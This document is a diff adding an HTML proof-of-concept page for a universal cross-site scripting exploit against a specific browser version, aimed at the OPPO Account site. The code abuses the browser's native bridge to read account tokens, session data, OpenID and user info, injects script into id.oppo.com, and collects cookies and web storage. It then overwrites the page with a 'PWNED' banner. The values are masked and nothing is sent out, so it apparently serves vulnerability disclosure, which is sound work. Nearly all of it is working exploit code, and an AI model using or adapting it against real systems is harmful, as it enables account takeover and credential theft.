@@ -1,0 +1,594 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Browser 45.15.2.1 OPPO Account UXSS PoC</title>
+<button id="go">Run one-click OPPO Account UXSS PoC</button>
+<pre id="log">ready</pre>
+
+<script>
+/* Serve this page from any remote HTTP(S) origin. */
+const TRUSTED_PENDING = "https://www.bing.com:81/";
+const TARGET = "https://id.oppo.com/v3/user-center/profile/personal-info?language=id-ID";
+const output = document.querySelector("#log");
+const log = message => {
+  output.textContent += `\n${performance.now().toFixed(1)} ${message}`;
+  console.log(`[OPPO UXSS PoC] ${message}`);
+};
+
+
+function targetOriginProof(pendingIdentityBridgeEvidence) {
+  
+  alert(document.domain);
+
+  const safeCall = callback => {
+    try {
+      return callback();
+    } catch (error) {
+      return `blocked: ${error && error.name ? error.name : "Error"}`;
+    }
+  };
+
+  const maskScalar = value => {
+    if (value === null || value === undefined || value === "") return value;
+    if (typeof value === "boolean") return value;
+    const text = String(value);
+    if (text.length <= 2) return "**";
+    if (text.length <= 6) return `${text.slice(0, 1)}***${text.slice(-1)}`;
+    return `${text.slice(0, 3)}${"*".repeat(Math.min(12, text.length - 6))}${text.slice(-3)}`;
+  };
+
+  const maskStructured = (value, depth = 0) => {
+    if (depth > 5) return "[redacted-depth-limit]";
+    if (value === null || value === undefined || typeof value === "boolean") {
+      return value;
+    }
+    if (Array.isArray(value)) {
+      return value.map(item => maskStructured(item, depth + 1));
+    }
+    if (typeof value === "object") {
+      const masked = {};
+      Object.keys(value).forEach(key => {
+        const safeKey = /@/.test(key) || /^\d{6,}$/.test(key) || key.length > 80
+          ? maskScalar(key)
+          : key;
+        masked[safeKey] = maskStructured(value[key], depth + 1);
+      });
+      return masked;
+    }
+    if (typeof value === "string") {
+      try {
+        const parsed = JSON.parse(value);
+        if (parsed && typeof parsed === "object") {
+          return maskStructured(parsed, depth + 1);
+        }
+      } catch (_) {}
+    }
+    return maskScalar(value);
+  };
+
+  if (!pendingIdentityBridgeEvidence) {
+    pendingIdentityBridgeEvidence = {
+      available: false,
+      reason: "no carried evidence"
+    };
+  }
+
+  const cookieEvidence = safeCall(() => document.cookie
+    ? document.cookie.split(";").filter(Boolean).map(item => {
+        const separator = item.indexOf("=");
+        const name = (separator >= 0 ? item.slice(0, separator) : item).trim();
+        const value = separator >= 0 ? item.slice(separator + 1) : "";
+        return {
+          name,
+          valueLength: value.length,
+          maskedValue: maskScalar(value)
+        };
+      })
+    : []);
+
+  const storageEvidence = storage => {
+    const entries = [];
+    for (let index = 0; index < storage.length; index += 1) {
+      const key = storage.key(index);
+      const value = storage.getItem(key);
+      entries.push({
+        key: /@/.test(key) || /^\d{6,}$/.test(key) || key.length > 80
+          ? maskScalar(key)
+          : key,
+        valueLength: value == null ? 0 : value.length,
+        maskedValue: maskStructured(value)
+      });
+    }
+    return entries;
+  };
+
+  const collectMaskedDomAccountEvidence = () => {
+    const candidates = [];
+    const ignored = /^(display name|nama tampilan|nickname|nama panggilan|username|user name|account name|nama akun|edit|ubah|save|simpan)$/i;
+    const add = (rawValue, source) => {
+      if (rawValue === null || rawValue === undefined) return;
+      const value = String(rawValue).replace(/\s+/g, " ").trim();
+      if (value.length < 2 || value.length > 160 || ignored.test(value)) return;
+      candidates.push({
+        readable: true,
+        route: source,
+        valueLength: value.length,
+        maskedValue: maskScalar(value)
+      });
+    };
+    const selectors = [
+      "input[name*=display i]", "input[id*=display i]",
+      "input[name*=nick i]", "input[id*=nick i]",
+      "input[name*=username i]", "input[id*=username i]",
+      "input[name*=account i]", "input[id*=account i]",
+      "[data-testid*=display i]", "[data-testid*=nick i]",
+      "[class*=display-name i]", "[class*=nickname i]",
+      "[class*=user-name i]", "[class*=account-name i]"
+    ];
+    safeCall(() => {
+      document.querySelectorAll(selectors.join(",")).forEach(element => {
+        add(element.value || element.textContent, "target DOM selector");
+      });
+    });
+    safeCall(() => {
+      Array.from(document.querySelectorAll("label,dt,span,p,div")).slice(0, 900)
+        .forEach(element => {
+          const label = String(element.textContent || "").replace(/\s+/g, " ").trim();
+          if (!/^(display name|nama tampilan|nickname|nama panggilan|user name|account name|nama akun)$/i.test(label)) return;
+          const relatedId = element.getAttribute("for");
+          const related = relatedId ? document.getElementById(relatedId) : null;
+          const sibling = element.nextElementSibling;
+          add(related && (related.value || related.textContent), "target DOM labelled field");
+          add(sibling && (sibling.value || sibling.textContent), "target DOM labelled sibling");
+        });
+    });
+    return candidates[0] || {
+      readable: false,
+      route: "target DOM",
+      valueLength: 0,
+      maskedValue: null
+    };
+  };
+
+  const bridgeCapabilities = {
+    BridgeCommonApi: typeof window.BridgeCommonApi,
+    BrowserPriv: typeof window.BrowserPriv,
+    bridgeProxy: typeof window.bridgeProxy,
+    getToken: typeof window.BridgeCommonApi?.getToken,
+    getOpenId: typeof window.BridgeCommonApi?.getOpenId,
+    getPrivateUserInfoImmediately:
+      typeof window.BrowserPriv?.getPrivateUserInfoImmediately,
+    getSession: typeof window.BrowserPriv?.getSession,
+    getUserInfo: typeof window.BrowserPriv?.getUserInfo,
+    getUserInfoImmediately: typeof window.BrowserPriv?.getUserInfoImmediately,
+    isLogin: typeof window.BrowserPriv?.isLogin,
+    HeytapAccountSdkNativeApi: typeof window.HeytapAccountSdkNativeApi,
+    accountSdkInvoke: typeof window.HeytapAccountSdkNativeApi?.invoke
+  };
+
+  const targetLocalStorage = safeCall(() => storageEvidence(localStorage));
+  const targetSessionStorage = safeCall(() => storageEvidence(sessionStorage));
+  const targetPageState = /(?:\/login|\/signin|auth\/login)/i.test(location.href) ||
+    /^(?:masuk|login|sign in)$/i.test(document.title.trim())
+    ? "target web login page"
+    : "target authenticated/profile route or unknown";
+  const targetDomAccount = targetPageState === "target web login page"
+    ? {
+        readable: false,
+        route: "target DOM skipped because committed page is login",
+        valueLength: 0,
+        maskedValue: null
+      }
+    : collectMaskedDomAccountEvidence();
+  const maskedTargetUrl = safeCall(() => {
+    const parsed = new URL(location.href);
+    Array.from(parsed.searchParams.keys()).forEach(key => {
+      const values = parsed.searchParams.getAll(key);
+      parsed.searchParams.delete(key);
+      values.forEach(value => parsed.searchParams.append(key, maskScalar(value)));
+    });
+    if (parsed.hash) parsed.hash = "#" + maskScalar(parsed.hash.slice(1));
+    return parsed.toString();
+  });
+  const proof = {
+    finding: "Cross-origin UXSS with full target-document control",
+    securityOrigin: location.origin,
+    documentDomain: document.domain,
+    targetUrl: maskedTargetUrl,
+    titleBeforeTakeover: document.title,
+    targetPageState,
+    targetDomReadable: !!document.body,
+    targetTextLength: document.body ? document.body.innerText.length : 0,
+    allowlistedPendingIdentityReadout: pendingIdentityBridgeEvidence,
+    nativeBridgeAvailability: bridgeCapabilities,
+    targetDomAccount,
+    cookies: cookieEvidence,
+    localStorage: targetLocalStorage,
+    sessionStorage: targetSessionStorage,
+    redactionPattern: "abc********xyz",
+    rawSensitiveValuesRendered: false,
+    proofPayloadOutboundRequestsMade: false
+  };
+
+  const escapeHtml = value => String(value)
+    .replaceAll("&", "&amp;")
+    .replaceAll("<", "&lt;")
+    .replaceAll(">", "&gt;");
+  const findMaskedAccountField = (value, wantedKeys, depth = 0) => {
+    if (depth > 5 || value === null || value === undefined) return null;
+    if (Array.isArray(value)) {
+      for (const item of value) {
+        const found = findMaskedAccountField(item, wantedKeys, depth + 1);
+        if (found !== null && found !== "") return found;
+      }
+      return null;
+    }
+    if (typeof value !== "object") return null;
+    for (const key of Object.keys(value)) {
+      const normalized = key.toLowerCase().replaceAll("_", "").replaceAll("-", "");
+      if (wantedKeys.includes(normalized) && value[key] !== null && value[key] !== "") {
+        return value[key];
+      }
+    }
+    for (const key of Object.keys(value)) {
+      const found = findMaskedAccountField(value[key], wantedKeys, depth + 1);
+      if (found !== null && found !== "") return found;
+    }
+    return null;
+  };
+  const pendingReadout = pendingIdentityBridgeEvidence || {};
+  const displayNameValue = [
+    pendingReadout.privateUserInfo?.maskedValue,
+    pendingReadout.userInfo?.maskedValue,
+    pendingReadout.commonUserInfo?.maskedValue
+  ].map(value => findMaskedAccountField(value, [
+    "displayname", "nickname", "nick", "username", "accountname", "name"
+  ])).find(value => value !== null && value !== "") ?? null;
+  const displayNameEntry = displayNameValue !== null
+    ? {
+        readable: true,
+        route: "native bridge user-info",
+        valueLength: String(displayNameValue).length,
+        maskedValue: displayNameValue
+      }
+    : targetDomAccount;
+  const findTargetStoredSecret = (pattern, label) => {
+    const sources = [
+      { route: "document.cookie", entries: cookieEvidence },
+      { route: "target localStorage", entries: targetLocalStorage },
+      { route: "target sessionStorage", entries: targetSessionStorage }
+    ];
+    for (const source of sources) {
+      if (!Array.isArray(source.entries)) continue;
+      for (const entry of source.entries) {
+        const key = String(entry.name || entry.key || "");
+        if (pattern.test(key) && Number(entry.valueLength || 0) > 0) {
+          return {
+            readable: true,
+            route: source.route + ": " + key,
+            valueLength: entry.valueLength,
+            maskedValue: entry.maskedValue
+          };
+        }
+      }
+    }
+    return {
+      readable: false,
+      route: label + " not JS-readable on target",
+      valueLength: 0,
+      maskedValue: null
+    };
+  };
+  const hasValue = entry => !!entry && entry.readable === true &&
+    entry.maskedValue !== null && entry.maskedValue !== undefined &&
+    entry.maskedValue !== "" &&
+    !(typeof entry.maskedValue === "object" &&
+      Object.keys(entry.maskedValue).length === 0);
+  const targetToken = findTargetStoredSecret(
+    /(?:^|[_-])(?:access|id|account|user)?token(?:$|[_-])|authorization/i,
+    "token"
+  );
+  const targetSession = findTargetStoredSecret(
+    /(?:session|sess|sid|sso|auth)/i,
+    "session"
+  );
+  const accountTokenEntry = hasValue(pendingReadout.accountToken)
+    ? pendingReadout.accountToken
+    : targetToken;
+  const userInfoEntry = hasValue(pendingReadout.privateUserInfo)
+    ? pendingReadout.privateUserInfo
+    : pendingReadout.userInfo;
+  const tableValue = entry => {
+    if (!entry) return "unavailable";
+    const value = entry.maskedValue;
+    if (value === null || value === undefined || value === "") {
+      return entry.readable ? "empty in this source" : "not JS-readable";
+    }
+    if (typeof value === "object") return JSON.stringify(value);
+    return String(value);
+  };
+  const rowFromEntry = (label, entry) => ({
+    label,
+    readable: hasValue(entry),
+    status: hasValue(entry) ? "readable" :
+      entry?.readable === true ? "empty" : "unavailable",
+    length: entry?.valueLength ?? 0,
+    value: tableValue(entry),
+    route: entry?.route || "unavailable"
+  });
+  const summaryRows = [
+    rowFromEntry("Display name", displayNameEntry),
+    rowFromEntry("Account token", accountTokenEntry),
+    rowFromEntry("Browser session", pendingReadout.session),
+    rowFromEntry("Target session-like", targetSession),
+    rowFromEntry("User info", userInfoEntry),
+    rowFromEntry("Device OpenID", pendingReadout.deviceOpenId),
+    {
+      label: "Login state",
+      readable: true,
+      status: pendingReadout.isLogin?.maskedValue === true ? "logged in" : "logged out",
+      length: "—",
+      value: "native=" + String(pendingReadout.isLogin?.maskedValue) +
+        "; target=" + targetPageState,
+      route: "BridgeCommonApi.isLogin + target URL/title"
+    }
+  ];
+  proof.maskedSummary = summaryRows;
+  const tableHtml = summaryRows.map(row =>
+    "<tr>" +
+      "<th>" + escapeHtml(row.label) + "</th>" +
+      "<td><div><span class='" + (row.readable ? "ok" : "no") + "'>" +
+        escapeHtml(row.status) + "</span>" +
+        "<span class=meta>length " + escapeHtml(row.length) + "</span></div>" +
+        "<div class=value>" + escapeHtml(row.value) + "</div>" +
+        "<div class=route>" + escapeHtml(row.route) + "</div></td>" +
+    "</tr>"
+  ).join("");
+  const json = escapeHtml(JSON.stringify(proof, null, 2));
+
+  document.open();
+  document.write(
+    "<!doctype html><meta charset=utf-8>" +
+    "<meta name=viewport content='width=device-width,initial-scale=1'>" +
+    "<title>[UXSS EVIDENCE] OPPO Account</title>" +
+    "<style>" +
+      "body{margin:0;background:#111827;color:#e5e7eb;font:15px/1.5 system-ui}" +
+      "main{max-width:900px;margin:32px auto;padding:24px}" +
+      "h1{color:#fb7185;margin:0 0 8px}" +
+      ".origin{color:#86efac;font-size:18px}" +
+      ".notice{padding:12px;border:1px solid #374151;border-radius:8px;background:#1f2937}" +
+      ".table-wrap{overflow:auto;border:1px solid #374151;border-radius:10px}" +
+      "table{width:calc(100vw - 48px);table-layout:fixed;border-collapse:collapse;background:#030712}" +
+      "th,td{padding:11px 8px;border-bottom:1px solid #253047;text-align:left;" +
+        "vertical-align:top;word-break:break-word}" +
+      "th{width:105px;color:#e2e8f0}" +
+      ".ok{color:#86efac}.no{color:#fda4af}" +
+      ".meta{margin-left:8px;color:#94a3b8;font-size:12px}" +
+      ".value{font-family:ui-monospace,monospace;word-break:break-all;color:#bfdbfe}" +
+      ".route{margin-top:5px;color:#94a3b8;font-size:11px;word-break:break-all}" +
+      "summary{cursor:pointer;margin:20px 0 10px;font-weight:700}" +
+      "pre{padding:16px;overflow:auto;white-space:pre-wrap;word-break:break-word;" +
+        "border-radius:8px;background:#030712;color:#bfdbfe}" +
+    "</style>" +
+    "<main>" +
+      "<h1>UXSS PWNED BY BADCAT</h1>" +
+      "<p class=origin>Executing origin: <b>" + escapeHtml(proof.securityOrigin) + "</b></p>" +
+      "<p class=notice>Full DOM read/write was demonstrated locally. " +
+        "Sensitive values are masked as prefix + stars + suffix before " +
+        "rendering. No raw secret, webhook, fetch, or exfiltration is used.</p>" +
+      "<h2>Masked account impact</h2>" +
+      "<div class=table-wrap><table>" +
+        "<thead><tr><th>Field</th><th>Masked evidence / source</th></tr></thead>" +
+        "<tbody>" + tableHtml + "</tbody>" +
+      "</table></div>" +
+      "<details><summary>Full masked local evidence</summary><pre>" + json + "</pre></details>" +
+    "</main>"
+  );
+  document.close();
+}
+
+// Intent/URI handling is sensitive to literal newlines in javascript: URLs.
+// Collapse the self-contained function to one line before sending it through
+// IFlow's singleTop intent path.
+const TARGET_PROOF_SOURCE = targetOriginProof.toString().replace(/\s+/g, " ");
+let SECOND_HOP = `javascript:(${TARGET_PROOF_SOURCE})()`;
+let ACCOUNT_SYNC_STATUS = {
+  requested: false,
+  reason: "not attempted"
+};
+
+function buildSecondHop(maskedEvidence) {
+  return `javascript:(${TARGET_PROOF_SOURCE})(${JSON.stringify(maskedEvidence)})`;
+}
+
+function maskPendingScalar(value) {
+  if (value === null || value === undefined || value === "") return value;
+  if (typeof value === "boolean") return value;
+  const text = String(value);
+  if (text.length <= 2) return "**";
+  if (text.length <= 6) return `${text.slice(0, 1)}***${text.slice(-1)}`;
+  return `${text.slice(0, 3)}${"*".repeat(Math.min(12, text.length - 6))}${text.slice(-3)}`;
+}
+
+function maskPendingStructured(value, depth = 0) {
+  if (depth > 5) return "[redacted-depth-limit]";
+  if (value === null || value === undefined || typeof value === "boolean") return value;
+  if (Array.isArray(value)) {
+    return value.map(item => maskPendingStructured(item, depth + 1));
+  }
+  if (typeof value === "object") {
+    const masked = {};
+    Object.keys(value).forEach(key => {
+      const safeKey = /@/.test(key) || /^\d{6,}$/.test(key) || key.length > 80
+        ? maskPendingScalar(key)
+        : key;
+      masked[safeKey] = maskPendingStructured(value[key], depth + 1);
+    });
+    return masked;
+  }
+  if (typeof value === "string") {
+    try {
+      const parsed = JSON.parse(value);
+      if (parsed && typeof parsed === "object") {
+        return maskPendingStructured(parsed, depth + 1);
+      }
+    } catch (_) {}
+  }
+  return maskPendingScalar(value);
+}
+
+function unwrapPendingBridgeResult(raw) {
+  let value = raw;
+  for (let depth = 0; depth < 3 && typeof value === "string"; depth += 1) {
+    try {
+      value = JSON.parse(value);
+    } catch (_) {
+      break;
+    }
+  }
+  if (value && typeof value === "object" && typeof value.code === "number") {
+    if (value.code !== 0) throw new Error("bridge response denied");
+    return value.data;
+  }
+  return value;
+}
+
+function collectMaskedPendingBridgeEvidence() {
+  const proxy = window.bridgeProxy;
+  const capture = (route, callback) => {
+    try {
+      const rawValue = callback();
+      const value = rawValue === undefined ? null : rawValue;
+      return {
+        readable: true,
+        route,
+        emptyBecauseLoggedOut: value === null || value === "",
+        valueLength: value == null ? 0 : String(value).length,
+        maskedValue: maskPendingStructured(value)
+      };
+    } catch (error) {
+      return {
+        readable: false,
+        error: error && error.name ? error.name : "Error"
+      };
+    }
+  };
+  const readProxy = method => capture("bridgeProxy.newCall", () => {
+    if (!proxy || typeof proxy.newCall !== "function") {
+      throw new Error("bridgeProxy unavailable");
+    }
+    return unwrapPendingBridgeResult(proxy.newCall(method, "{}", ""));
+  });
+  const readDirect = (objectName, methodName) => capture(
+    `${objectName}.${methodName}`,
+    () => {
+      const host = window[objectName];
+      if (!host || typeof host[methodName] !== "function") {
+        throw new Error("direct bridge method unavailable");
+      }
+      return host[methodName]();
+    }
+  );
+
+  return {
+    policyIdentity: TRUSTED_PENDING,
+    bridgeProxyAvailable: typeof proxy,
+    accountToken: readProxy("BridgeCommonApi.getToken"),
+    deviceOpenId: readProxy("BridgeCommonApi.getOpenId"),
+    isLogin: readProxy("BridgeCommonApi.isLogin"),
+    privateUserInfo: readProxy("BrowserPriv.getPrivateUserInfoImmediately"),
+    privateUserInfoCompat: readDirect("BrowserPriv", "getPrivateUserInfoImmediately"),
+    session: readDirect("BrowserPriv", "getSession"),
+    userInfo: readDirect("BrowserPriv", "getUserInfoImmediately"),
+    commonUserInfo: readDirect("BridgeCommonApi", "getUserInfo"),
+    userAgent: readDirect("BrowserPriv", "getUserAgent")
+  };
+}
+
+function requestBrowserAccountSyncIfAvailable() {
+  try {
+    const host = window.BrowserPriv;
+    if (!host || typeof host.isLogin !== "function") {
+      return { requested: false, reason: "BrowserPriv.isLogin unavailable" };
+    }
+    const systemAccountLoggedIn = host.isLogin() === true;
+    if (!systemAccountLoggedIn) {
+      return {
+        requested: false,
+        systemAccountLoggedIn: false,
+        reason: "native account SDK reports logged out"
+      };
+    }
+    if (typeof host.getUserInfo !== "function") {
+      return {
+        requested: false,
+        systemAccountLoggedIn: true,
+        reason: "BrowserPriv.getUserInfo unavailable"
+      };
+    }
+    host.getUserInfo();
+    return {
+      requested: true,
+      systemAccountLoggedIn: true,
+      route: "BrowserPriv.getUserInfo",
+      reason: "requested native-account to iFlow-session synchronization"
+    };
+  } catch (error) {
+    return {
+      requested: false,
+      reason: error && error.name ? error.name : "Error"
+    };
+  }
+}
+
+function bridgeCall(url, label) {
+  try {
+    BrowserPriv.openPageByIFlow(url);
+    log(`${label}: returned`);
+  } catch (error) {
+    log(`${label}: ${error}`);
+  }
+}
+
+function delayedSecondHop(remaining, attempt) {
+  if (remaining === 0) {
+    const evidence = collectMaskedPendingBridgeEvidence();
+    evidence.accountSync = ACCOUNT_SYNC_STATUS;
+    SECOND_HOP = buildSecondHop(evidence);
+    bridgeCall(SECOND_HOP, `target-origin-proof-${attempt}`);
+    return;
+  }
+
+  try {
+    appJsBridge.callApi(
+      "prefetchBrowserUrlList",
+      [`${location.origin}/prefetch-oppo-${attempt}-${remaining}`],
+      () => delayedSecondHop(remaining - 1, attempt)
+    );
+  } catch (error) {
+    log(`delay-${attempt}-${remaining}: ${error}`);
+  }
+}
+
+document.querySelector("#go").addEventListener("click", () => {
+  log(`starting pending navigation to ${TRUSTED_PENDING}`);
+
+
+  let armed = false;
+  const policyProbe = setInterval(() => {
+    if (armed) return;
+    try {
+      BrowserPriv.getAndroidVersion();
+      armed = true;
+      clearInterval(policyProbe);
+      ACCOUNT_SYNC_STATUS = requestBrowserAccountSyncIfAvailable();
+     
+      delayedSecondHop(16, 1);
+      bridgeCall(TARGET, "oppo-target");
+    } catch (_) {
+
+    }
+  }, 25);
+
+  location.href = TRUSTED_PENDING;
+});
+</script>
